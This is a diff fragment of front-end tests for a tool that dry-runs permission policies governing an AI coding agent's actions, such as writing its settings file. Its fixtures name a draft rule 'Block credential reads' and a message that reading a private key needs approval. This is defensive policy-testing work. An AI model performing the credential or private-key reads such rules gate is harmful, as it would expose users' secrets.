++  it("tests the live policy without a session, a device or a draft", async () => {
++    const calls = stubFetch({ changes: [] });
++    renderTester();
++
++    fireEvent.click(screen.getByRole("button", { name: "Test action" }));
++
++    await screen.findByText("Reading a private key needs approval.");
++    const dryRun = calls.find((call) => call.url.includes(CONNECT_PATHS.evaluateDryRun));
++    expect(dryRun?.body).toEqual({
++      agentName: "claude-code",
++      actionClass: "file.write",
++      target: ".claude/settings.json",
++    });
++    expect(calls.some((call) => call.url.endsWith(CONNECT_PATHS.evaluate))).toBe(false);
++    expect(screen.getByText("Dry run: nothing was recorded.")).toBeTruthy();
++    expect(screen.queryByText(/SHA-256/)).toBeNull();
++  });
++
++  it("offers only drafts that can still be tried and sends the chosen one", async () => {
++    const calls = stubFetch(draftsBody);
++    renderTester();
++
++    fireEvent.click(await screen.findByRole("combobox", { name: "Policy to test" }));
++    expect(screen.queryByRole("option", { name: "Draft: Old change" })).toBeNull();
++    fireEvent.click(screen.getByRole("option", { name: "Draft: Block credential reads" }));
++    fireEvent.click(screen.getByRole("button", { name: "Test action" }));
++
++    await waitFor(() => {
++      const dryRun = calls.find((call) => call.url.includes(CONNECT_PATHS.evaluateDryRun));
++      expect(dryRun?.body).toMatchObject({ policyChangeId: "pc_1" });
++    });
++  });
++
++  it("hides the policy choice while there is no draft", async () => {
++    const calls = stubFetch({ changes: [] });
++    renderTester();
++
++    await waitFor(() => expect(calls.length).toBeGreaterThan(0));
++    expect(screen.queryByRole("combobox", { name: "Policy to test" })).toBeNull();
++  });
++});
